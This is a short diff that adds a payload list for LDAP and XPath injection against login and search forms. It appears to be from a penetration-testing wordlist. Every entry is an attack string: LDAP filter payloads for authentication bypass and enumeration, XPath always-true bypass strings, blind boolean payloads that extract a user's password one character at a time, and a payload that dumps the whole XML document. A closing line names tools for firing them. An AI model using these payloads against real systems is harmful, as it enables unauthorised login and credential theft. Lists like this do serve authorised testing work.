@@ -1,0 +1,21 @@
+# LDAP & XPath Injection — inject into directory/XML queries (login forms, search).
+# --- LDAP: auth bypass & boolean tests (inject into user/filter) ---
+*
+*)(&
+*))%00
+*)(uid=*))(|(uid=*
+admin)(&))
+admin)(!(&(1=0
+*)(objectClass=*
+# --- LDAP: wildcard enumeration ---
+a*
+# --- XPath injection: auth bypass ---
+' or '1'='1
+' or 1=1 or ''='
+x' or name()='username' or 'x'='y
+# --- XPath blind boolean extraction ---
+' and string-length(//user[1]/password)=8 and '1'='1
+' and substring(//user[1]/password,1,1)='a' and '1'='1
+# --- XPath to dump the whole document ---
+']|//*|//*['
+# Tools: ldapsearch, xcat (blind XPath), Burp Intruder with these as payloads
